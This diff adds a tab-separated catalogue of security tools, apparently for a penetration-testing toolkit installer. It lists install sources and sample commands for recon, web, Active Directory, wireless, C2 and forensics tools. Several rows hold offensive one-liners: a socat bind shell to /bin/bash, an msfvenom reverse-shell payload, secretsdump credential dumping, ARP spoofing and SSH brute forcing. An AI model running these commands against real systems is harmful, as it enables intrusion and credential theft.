@@ -1,0 +1,179 @@
+id	cat	name	method	target	usage
+subfinder	recon	subfinder	apt	subfinder	subfinder -d {target} -silent
+assetfinder	recon	assetfinder	go	github.com/tomnomnom/assetfinder	assetfinder --subs-only {target}
+amass	recon	amass	apt	amass	amass enum -passive -d {target}
+dnsx	recon	dnsx	apt	dnsx	dnsx -d {target} -a -resp
+naabu	recon	naabu	apt	naabu	naabu -host {target} -top-ports 1000
+httpx	recon	httpx	apt	httpx-toolkit	httpx -l hosts.txt -title -tech-detect -sc
+katana	recon	katana	apt	katana	katana -u https://{target} -d 3
+gau	recon	gau	apt	gau	gau {target} --threads 5
+waybackurls	recon	waybackurls	go	github.com/tomnomnom/waybackurls	waybackurls {target}
+anew	recon	anew	go	github.com/tomnomnom/anew	cat new.txt | anew all.txt
+nuclei	recon	nuclei	apt	nuclei	nuclei -u https://{target} -severity high,critical
+unfurl	recon	unfurl	go	github.com/tomnomnom/unfurl	unfurl domains < urls.txt
+nmap	network	nmap	apt	nmap	nmap -sV -sC -p- -T4 -oA scan_{target} {target}
+masscan	network	masscan	apt	masscan	masscan -p1-65535 --rate 2000 {target}
+rustscan	network	rustscan	apt	rustscan	rustscan -a {target} -- -sV -sC
+netcat	network	netcat	apt	netcat-openbsd	nc -lvnp 4444
+socat	network	socat	apt	socat	socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash
+tcpdump	network	tcpdump	apt	tcpdump	tcpdump -i any -nn -w cap.pcap
+wireshark	network	wireshark	apt	wireshark	wireshark
+bettercap	network	bettercap	apt	bettercap	bettercap -iface eth0
+responder	network	responder	apt	responder	responder -I eth0 -wrv
+mitm6	network	mitm6	pipx	mitm6	mitm6 -d {target}
+ettercap	network	ettercap	apt	ettercap-text-only	ettercap -T -i eth0 -M arp
+arpspoof	network	arpspoof	apt	dsniff	arpspoof -i eth0 -t 10.10.20.10 10.10.20.1
+mitmproxy	network	mitmproxy	pipx	mitmproxy	mitmproxy -p 8080
+chisel	network	chisel	apt	chisel	chisel server -p 8080 --reverse
+ligolo-ng	network	ligolo-ng	apt	ligolo-ng	ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+proxychains4	network	proxychains4	apt	proxychains4	proxychains4 nmap -sT -Pn {target}
+sshuttle	network	sshuttle	pipx	sshuttle	sshuttle -r user@host 10.10.20.0/24
+gost	network	gost	go	github.com/ginuerzh/gost	gost -L socks5://:1080
+iodine	network	iodine	apt	iodine	iodine -f -P pass t1.{target}
+dnscat2	network	dnscat2	git	github.com/iagox86/dnscat2	ruby dnscat2.rb --dns port=53,domain={target}
+ffuf	web	ffuf	apt	ffuf	ffuf -u https://{target}/FUZZ -w wl.txt -mc 200,301,403
+gobuster	web	gobuster	apt	gobuster	gobuster dir -u https://{target} -w wl.txt -x php,txt,bak
+feroxbuster	web	feroxbuster	apt	feroxbuster	feroxbuster -u https://{target} -w wl.txt
+dirsearch	web	dirsearch	apt	dirsearch	dirsearch -u https://{target}
+whatweb	web	whatweb	apt	whatweb	whatweb -a 3 https://{target}
+wafw00f	web	wafw00f	apt	wafw00f	wafw00f https://{target}
+nikto	web	nikto	apt	nikto	nikto -h https://{target}
+arjun	web	arjun	pipx	arjun	arjun -u https://{target} -m GET
+paramspider	web	paramspider	pipx	paramspider	paramspider -d {target}
+sqlmap	web	sqlmap	apt	sqlmap	sqlmap -u "https://{target}/?id=1" --batch --dbs
+ghauri	web	ghauri	pipx	ghauri	ghauri -u "https://{target}/?id=1" --dbs
+xsstrike	web	XSStrike	git	github.com/s0md3v/XSStrike	python3 XSStrike.py -u "https://{target}/?q=1"
+dalfox	web	dalfox	go	github.com/hahwul/dalfox/v2	dalfox url "https://{target}/?q=1"
+commix	web	commix	apt	commix	commix --url="https://{target}/?id=1"
+lfimap	web	lfimap	pipx	lfimap	lfimap -u "https://{target}/?f=1"
+ssrfmap	web	ssrfmap	git	github.com/swisskyrepo/SSRFmap	python3 ssrfmap.py -r req.txt -p url
+jwt_tool	web	jwt_tool	git	github.com/ticarpi/jwt_tool	python3 jwt_tool.py <JWT> -T
+ysoserial	web	ysoserial	bin	https://github.com/frohoff/ysoserial/releases/latest/download/ysoserial-all.jar	java -jar ysoserial-all.jar CommonsCollections5 id
+kiterunner	web	kiterunner	bin	https://github.com/assetnote/kiterunner/releases/latest/download/kr_linux_amd64.tar.gz	kr scan https://{target} -w routes.kite
+graphw00f	web	graphw00f	pipx	graphw00f	graphw00f -d -f -t https://{target}/graphql
+clairvoyance	web	clairvoyance	pipx	clairvoyance	clairvoyance -o schema.json https://{target}/graphql
+wpscan	web	wpscan	apt	wpscan	wpscan --url https://{target} -e ap,u
+joomscan	web	joomscan	apt	joomscan	joomscan -u https://{target}
+droopescan	web	droopescan	pipx	droopescan	droopescan scan drupal -u https://{target}
+drupwn	web	drupwn	git	github.com/immunIT/drupwn	python3 drupwn --enum https://{target}
+cmseek	web	cmseek	git	github.com/Tuhinshubhra/CMSeeK	python3 cmseek.py -u https://{target}
+smuggler	web	smuggler	git	github.com/defparam/smuggler	python3 smuggler.py -u https://{target}
+interactsh	web	interactsh	apt	interactsh-client	interactsh-client
+xxeinjector	web	xxeinjector	git	github.com/enjoiz/XXEinjector	ruby XXEinjector.rb --host=x --file=req.txt
+nosqlmap	web	nosqlmap	git	github.com/codingo/NoSQLMap	python3 nosqlmap.py
+burpsuite	web	Burp_Suite	apt	burpsuite	burpsuite
+zaproxy	web	ZAP	apt	zaproxy	zaproxy
+sharphound	ad	SharpHound	bin	https://github.com/SpecterOps/SharpHound/releases/latest/download/SharpHound.zip	SharpHound.exe -c All # windows binary; copy to target
+bloodhound	ad	BloodHound	apt	bloodhound.py	bloodhound-python -u user -p pass -d {target} -ns DC
+netexec	ad	NetExec	apt	netexec	nxc smb {target} -u user -p pass
+impacket	ad	Impacket	apt	impacket-scripts	impacket-secretsdump domain/user:pass@{target}
+certipy	ad	Certipy	pipx	certipy-ad	certipy find -u user@dom -p pass -dc-ip {target} # package renamed certipy-ad
+evil-winrm	ad	Evil-WinRM	apt	evil-winrm	evil-winrm -i {target} -u user -p pass
+kerbrute	ad	Kerbrute	bin	https://github.com/ropnop/kerbrute/releases/latest/download/kerbrute_linux_amd64	kerbrute userenum -d dom --dc {target} users.txt
+enum4linux-ng	ad	enum4linux-ng	pipx	enum4linux-ng	enum4linux-ng -A {target}
+ldapdomaindump	ad	ldapdomaindump	pipx	ldapdomaindump	ldapdomaindump -u dom\\user -p pass {target}
+smbmap	ad	smbmap	pipx	smbmap	smbmap -H {target} -u user -p pass
+coercer	ad	Coercer	pipx	coercer	coercer coerce -t {target} -u user -p pass
+pingcastle	ad	PingCastle	manual	https://www.pingcastle.com/download/	PingCastle.exe --healthcheck
+windapsearch	ad	windapsearch	git	github.com/ropnop/windapsearch	python3 windapsearch.py -d dom --dc-ip {target} -U
+hashcat	creds	Hashcat	apt	hashcat	hashcat -m 1000 hashes.txt rockyou.txt
+john	creds	John	apt	john	john --wordlist=rockyou.txt hashes.txt
+hydra	creds	Hydra	apt	hydra	hydra -L users.txt -P pass.txt {target} ssh
+medusa	creds	Medusa	apt	medusa	medusa -h {target} -U users.txt -P pass.txt -M ssh
+ncrack	creds	Ncrack	apt	ncrack	ncrack -U users.txt -P pass.txt {target}:22
+crunch	creds	crunch	apt	crunch	crunch 8 8 -t Pass@@@ -o wl.txt
+cewl	creds	CeWL	apt	cewl	cewl https://{target} -d 2 -m 5 -w wl.txt
+cupp	creds	Cupp	pipx	cupp	cupp -i
+hashid	creds	hashID	pipx	hashid	hashid <hash>
+patator	creds	Patator	git	github.com/lanjelot/patator	python3 patator.py ssh_login host={target}
+seclists	wordlists	SecLists	apt	seclists	ls /usr/share/seclists
+payloadsallthethings	wordlists	PayloadsAllTheThings	git	github.com/swisskyrepo/PayloadsAllTheThings	ls PayloadsAllTheThings
+fuzzdb	wordlists	FuzzDB	git	github.com/fuzzdb-project/fuzzdb	ls fuzzdb
+prowler	cloud	Prowler	pipx	prowler	prowler aws
+scoutsuite	cloud	ScoutSuite	pipx	scoutsuite	scout aws
+pacu	cloud	Pacu	pipx	pacu	pacu
+cloudfox	cloud	CloudFox	go	github.com/BishopFox/cloudfox	cloudfox aws --profile default all-checks
+cloudgoat	cloud	CloudGoat	git	github.com/RhinoSecurityLabs/cloudgoat	./cloudgoat.py create scenario
+roadtools	cloud	ROADtools	pipx	roadrecon	roadrecon auth -u user@dom -p pass
+trivy	cloud	Trivy	apt	trivy	trivy image {target}
+grype	cloud	Grype	apt	grype	grype {target}
+syft	cloud	Syft	apt	syft	syft {target}
+kube-hunter	cloud	kube-hunter	pipx	kube-hunter	kube-hunter --remote {target}
+kube-bench	cloud	kube-bench	apt	kube-bench	kube-bench
+kubescape	cloud	Kubescape	apt	kubescape	kubescape scan
+checkov	cloud	Checkov	pipx	checkov	checkov -d .
+tfsec	cloud	tfsec	go	github.com/aquasecurity/tfsec/cmd/tfsec	tfsec .
+aircrack-ng	wireless	Aircrack-ng	apt	aircrack-ng	aircrack-ng cap.cap -w wl.txt
+hcxdumptool	wireless	hcxdumptool	apt	hcxdumptool	hcxdumptool -i wlan0 -o dump.pcapng
+hcxtools	wireless	hcxtools	apt	hcxtools	hcxpcapngtool dump.pcapng -o hash.hc22000
+wifite	wireless	Wifite	apt	wifite	wifite --kill
+airgeddon	wireless	Airgeddon	git	github.com/v1s1t0r1sh3r3/airgeddon	bash airgeddon.sh
+wifiphisher	wireless	Wifiphisher	apt	wifiphisher	wifiphisher
+eaphammer	wireless	EAPHammer	git	github.com/s0lst1c3/eaphammer	python3 eaphammer --interface wlan0 --essid test
+kismet	wireless	Kismet	apt	kismet	kismet -c wlan0
+reaver	wireless	Reaver	apt	reaver	reaver -i wlan0 -b BSSID -vv
+mdk4	wireless	MDK4	apt	mdk4	mdk4 wlan0 d
+metasploit	exploit	Metasploit	apt	metasploit-framework	msfconsole
+searchsploit	exploit	ExploitDB	apt	exploitdb	searchsploit apache 2.4.49
+msfvenom	exploit	msfvenom	apt	metasploit-framework	msfvenom -p linux/x64/shell_reverse_tcp LHOST=x LPORT=4444 -f elf -o s.elf
+routersploit	exploit	RouterSploit	git	github.com/threat9/routersploit	python3 rsf.py
+linux-exploit-suggester	exploit	LES	git	github.com/mzet-/linux-exploit-suggester	./linux-exploit-suggester.sh
+wesng	exploit	WES-NG	pipx	wes	wes scan.txt
+pwncat-cs	exploit	pwncat-cs	pipx	pwncat-cs	pwncat-cs -lp 4444
+beef	exploit	BeEF	apt	beef-xss	beef-xss
+pwntools	re	pwntools	pipx	pwntools	python3 -c "from pwn import *"
+ghidra	re	Ghidra	apt	ghidra	ghidra
+radare2	re	radare2	apt	radare2	r2 ./binary
+rizin	re	rizin	apt	rizin	rizin ./binary
+cutter	re	Cutter	apt	cutter	cutter ./binary
+gdb	re	GDB	apt	gdb	gdb ./binary
+pwndbg	re	pwndbg	git	github.com/pwndbg/pwndbg	./setup.sh
+gef	re	GEF	git	github.com/hugsy/gef	echo "source ~/gef/gef.py" >> ~/.gdbinit
+ropper	re	Ropper	pipx	ropper	ropper -f ./binary --search "pop rdi"
+ropgadget	re	ROPgadget	pipx	ROPgadget	ROPgadget --binary ./binary
+angr	re	angr	pipx	angr	python3 -c "import angr"
+frida	re	Frida	pipx	frida	frida -U -f com.app
+objection	re	Objection	pipx	objection	objection -g com.app explore
+jadx	re	JADX	apt	jadx	jadx-gui app.apk
+apktool	re	Apktool	apt	apktool	apktool d app.apk
+dex2jar	re	dex2jar	apt	dex2jar	d2j-dex2jar.sh app.apk
+detect-it-easy	re	Detect_It_Easy	bin	https://github.com/horsicq/Detect-It-Easy/releases/latest/download/die_linux_x64.tar.gz	diec ./binary
+capa	re	capa	pipx	flare-capa	capa ./binary
+floss	re	FLOSS	pipx	flare-floss	floss ./binary
+yara	re	YARA	apt	yara	yara rules.yar ./sample
+binwalk	re	binwalk	apt	binwalk	binwalk -e firmware.bin
+ltrace	re	ltrace	apt	ltrace	ltrace ./binary
+strace	re	strace	apt	strace	strace -f ./binary
+volatility3	forensics	Volatility3	pipx	volatility3	vol -f mem.raw windows.pslist
+autopsy	forensics	Autopsy	apt	autopsy	autopsy
+sleuthkit	forensics	Sleuth_Kit	apt	sleuthkit	fls -r img.dd
+plaso	forensics	Plaso	pipx	plaso	log2timeline.py tl.plaso img.dd
+velociraptor	forensics	Velociraptor	bin	https://github.com/Velocidex/velociraptor/releases/latest/download/velociraptor-v0.72.0-linux-amd64	./velociraptor --config server.config.yaml frontend
+hayabusa	forensics	Hayabusa	bin	https://github.com/Yamato-Security/hayabusa/releases/latest/download/hayabusa-3.3.0-linux-x64-musl.zip	./hayabusa csv-timeline -d evtx/
+chainsaw	forensics	Chainsaw	bin	https://github.com/WithSecureLabs/chainsaw/releases/latest/download/chainsaw_all_platforms+rules.zip	chainsaw hunt evtx/ -s sigma/
+zeek	forensics	Zeek	apt	zeek	zeek -i eth0 -r cap.pcap
+suricata	forensics	Suricata	apt	suricata	suricata -r cap.pcap
+cyberchef	forensics	CyberChef	docker	gchq/cyberchef	docker run -p 8000:8000 gchq/cyberchef
+bulk-extractor	forensics	bulk_extractor	apt	bulk-extractor	bulk_extractor -o out img.dd
+foremost	forensics	Foremost	apt	foremost	foremost -i img.dd -o out
+exiftool	forensics	ExifTool	apt	libimage-exiftool-perl	exiftool file.jpg
+mobsf	forensics	MobSF	docker	opensecurity/mobile-security-framework-mobsf	docker run -p 8000:8000 opensecurity/mobile-security-framework-mobsf
+drozer	mobile	Drozer	pipx	drozer	drozer console connect
+needle	mobile	Needle	git	github.com/withsecurelabs/needle	python3 needle.py
+androgoat	mobile	AndroGoat	docker	ghcr.io/overflow0x/androgoat	docker run -p 8080:8080 ghcr.io/overflow0x/androgoat
+sliver	c2	Sliver	bin	https://github.com/BishopFox/sliver/releases/latest/download/sliver-server_linux	./sliver-server
+mythic	c2	Mythic	docker	itsafeaturemythic/mythic-python	./mythic-cli start
+havoc	c2	Havoc	git	github.com/HavocFramework/Havoc	make -C Havoc
+adaptixc2	c2	AdaptixC2	git	github.com/Adaptix-Framework/AdaptixC2	make -C AdaptixC2
+empire	c2	Empire	git	github.com/BC-SECURITY/Empire	./setup/install.sh
+poshc2	c2	PoshC2	git	github.com/n1nj4sec/poshc2	./install.sh
+caldera	c2	Caldera	docker	mitre/caldera	docker run -p 8888:8888 mitre/caldera
+covenant	c2	Covenant	git	github.com/cobbr/Covenant	dotnet run
+osquery	blue	osquery	deb	https://github.com/osquery/osquery/releases/latest/download/osquery_5.19.0.linux_amd64.deb	osqueryi # official deb; resolver handles renames
+wazuh	blue	Wazuh	docker	wazuh/wazuh	docker compose up
+thehive	blue	TheHive	docker	strangebee/thehive	docker compose up
+misp	blue	MISP	docker	coolacid/misp-docker	docker compose up
+opencti	blue	OpenCTI	docker	opencti/platform	docker compose up
+rita	blue	RITA	git	github.com/activecm/rita	rita import pcap/ db
+atomic-red-team	blue	Atomic_Red_Team	git	github.com/redcanaryco/atomic-red-team	cd atomics && ./run_all.sh
+sigma	blue	Sigma	git	github.com/SigmaHQ/sigma	ls rules/
